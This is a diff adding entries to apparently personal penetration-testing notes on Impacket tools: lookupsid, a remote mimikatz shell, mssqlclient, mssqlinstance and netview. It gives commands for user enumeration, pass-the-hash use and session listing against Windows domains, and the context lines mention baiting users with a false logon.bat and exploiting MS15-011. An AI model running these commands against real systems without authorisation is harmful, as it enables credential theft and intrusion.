@@ -177,3 +177,74 @@ exe = /tmp/exefule
 - Could be used to get authentication requests and then code execution
   - send users false logon.bat etc 
 - Can be used as part of MS15-011 exploit 
+
+## lookupsid
+
+- Can be used with pth
+- enumerates users and sids 
+
+```
+python3 lookupsid.py -target-ip ip user:password 
+```
+
+## mimikatz
+
+- can be used with pth
+- You have to have mimikatz  running on the target machine 
+  - <https://github.com/SecureAuthCorp/impacket/issues/428>
+- within mimikatz on the target:
+
+```
+mimikatz # rpc::server
+```
+
+- From attacker laptop:
+
+```
+python3 mimikatz/py domain/user@ip
+```
+
+- You then get a mimikatz shell from which you can execute mimi commands
+
+## mqtt_check
+
+- add notes here 
+
+## msqlclient
+
+- can be used with PTH
+- Use -windows-auth for windows auth 
+- interactive SQL client for mssql
+
+```
+python3 mssqlclient.py -p port domain/username:password@target 
+```
+
+- Once the command prompt returns can execute SQL commands
+
+- SQL> SELECT name FROM master.dbo.sysdatabases 
+
+## mssqlinstance
+
+- queries remote host for MSSQL instances
+
+```
+python3 mssqlinstance.py target
+```
+
+## netview
+
+- retruns a list of sessions opened at the target hos
+- You have to be able to resolve the domain machiens netbios names 
+- Can query the whole domain:
+
+```
+python3 netview.py -target ip domain/username 
+```
+
+- Or just a single machine:
+
+```
+python3 netview.py -target ip username 
+```
+
